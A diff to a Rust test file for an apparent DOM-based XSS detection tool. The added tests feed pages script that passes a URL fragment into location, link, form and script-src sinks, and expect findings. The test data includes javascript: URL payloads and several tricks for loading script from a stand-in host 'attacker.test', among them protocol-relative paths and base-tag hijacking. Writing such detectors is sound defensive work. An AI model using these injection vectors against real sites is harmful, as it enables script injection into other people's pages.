@@ -7,7 +7,7 @@ use renderer_heap::{Value, World};
 use renderer_html::Parser;
 use renderer_js::interpret::Rest as Script;
 use renderer_page::{Answer, Pages, Rest, Visit};
-use renderer_solver::{Explorer, Finding, Sink, Waits};
+use renderer_solver::{Came, Explorer, Finding, Sink, Step, Waits};
 
 const VISIT: &[(&str, &str)] = &[
     ("location.hash", "#a"),
@@ -33,7 +33,7 @@ fn explore(markup: &str) -> (Vec<Finding>, i32) {
 /// Whether a page whose sources hold these texts calls `alert`.
 fn fires(markup: &str, finding: &Finding) -> bool {
     let set = |name: &str, visit: &str| {
-        let text = finding.steps.iter().find(|(source, _)| source == name);
+        let text = finding.set.iter().find(|(source, _)| source == name);
         text.map_or(visit.to_owned(), |(_, text)| text.clone())
     };
     let sources: Vec<_> = VISIT
@@ -93,7 +93,7 @@ fn check_at(sink: Sink, markup: &str, expected: &[(&str, &str)]) {
     }
     let steps: Vec<_> = found
         .iter()
-        .map(|finding| match &finding.steps[..] {
+        .map(|finding| match &finding.set[..] {
             [(source, text)] => (&source[..], &text[..]),
             steps => panic!("{steps:?}"),
         })
@@ -270,5 +270,123 @@ fn what_is_only_assumed_is_said() {
     assert_eq!(
         (explorer.findings.len(), explorer.assumed().count()),
         (1, 0)
+    );
+}
+
+/// The attack on a page at `https://a.test/p/x` that has a program run from an address, and what the attacker does for it.
+fn check_address(script: &str, sink: Sink, opened: &str, served: &str) {
+    let store = renderer_page::store();
+    let markup = format!("<!doctype html><body><script>{script}</script>");
+    let visit = [
+        ("location.href", "https://a.test/p/x?q#a"),
+        ("location.hash", "#a"),
+        ("location.search", "?q"),
+    ];
+    let mut explorer = Explorer::new(&store, &markup, &Visit::of(&visit));
+    for _ in 0..1000 {
+        let waits = explorer.turn(1000);
+        for ask in explorer.asks() {
+            explorer.came(ask.number, Came::Unsent);
+        }
+        if matches!(waits, Waits::Nothing | Waits::Again(4..)) {
+            break;
+        }
+    }
+    let mut steps = Vec::new();
+    if !served.is_empty() {
+        steps.push(Step::Serve {
+            address: served.to_owned(),
+            body: "alert(1)".to_owned(),
+        });
+    }
+    steps.push(Step::Open {
+        address: format!("https://a.test/p/x{opened}"),
+        name: None,
+    });
+    let found: Vec<_> = explorer.findings.iter().collect();
+    let [finding] = &found[..] else {
+        panic!("one finding: {found:?} {:?}\n{script}", explorer.unsought());
+    };
+    assert_eq!((finding.sink, &finding.steps), (sink, &steps), "{script}");
+    assert_eq!(explorer.unsought(), [""; 0], "{script}");
+}
+
+#[test]
+fn an_address_runs_a_program_or_loads_one() {
+    let text = "var text = location.hash.slice(1);";
+    let runs = "?q#javascript:alert(1)//";
+    for script in [
+        "location.assign(text)",
+        "location.replace(text)",
+        "document.location = text",
+        "var a = document.createElement('a'); a.setAttribute('href', text); a.click()",
+        "document.body.append(document.createElement('form')); document.forms[0].action = text;
+         document.forms[0].submit()",
+    ] {
+        let sink = match script {
+            script if script.contains("click") => Sink::Link,
+            script if script.contains("submit") => Sink::Form,
+            _ => Sink::Location,
+        };
+        check_address(&format!("{text} {script}"), sink, runs, "");
+    }
+    let load = "var s = document.createElement('script'); s.src = text; document.body.append(s);";
+    for (before, opened, served) in [
+        ("", "https://attacker.test/", "https://attacker.test/"),
+        (
+            "text = 'https:' + text;",
+            "//attacker.test/",
+            "https://attacker.test/",
+        ),
+        (
+            "text = location.origin + text + '/s.js';",
+            ".attacker.test/",
+            "https://a.test.attacker.test//s.js",
+        ),
+        (
+            "text = '/' + text;",
+            "/attacker.test/",
+            "https://attacker.test/",
+        ),
+        (
+            "document.head.innerHTML = '<base>'; document.head.firstChild.href = text; text = 's.js';",
+            "https://attacker.test/",
+            "https://attacker.test/s.js",
+        ),
+        (
+            "if (text.startsWith('http')) throw 0;",
+            "//attacker.test/",
+            "https://attacker.test/",
+        ),
+    ] {
+        let script = format!("{text} {before} {load}");
+        check_address(&script, Sink::Script, &format!("?q#{opened}"), served);
+    }
+}
+
+/// A page whose text cannot leave its path is not attacked, and one that nobody could attack says so.
+#[test]
+fn what_is_not_sought_is_said() {
+    let store = renderer_page::store();
+    let of = |script: &str| {
+        let page = format!("<body><p id=p></p><script>{script}</script>");
+        let mut explorer = Explorer::new(&store, &page, &Visit::of(VISIT));
+        while !matches!(explorer.turn(1000), Waits::Nothing | Waits::Again(4..)) {
+            for ask in explorer.asks() {
+                explorer.came(ask.number, Came::Unsent);
+            }
+        }
+        assert!(explorer.findings.is_empty(), "{script}");
+        explorer.unsought()
+    };
+    let load = "var s = document.createElement('script'); s.src = '/p/' + name; p.append(s);";
+    assert_eq!(of(load), [""; 0]);
+    assert_eq!(
+        of("onmessage = e => p.innerHTML = e.data"),
+        ["a message of another page was not sent"]
+    );
+    assert_eq!(
+        of("p.onclick = print"),
+        ["an act of the person was not done: click"]
     );
 }
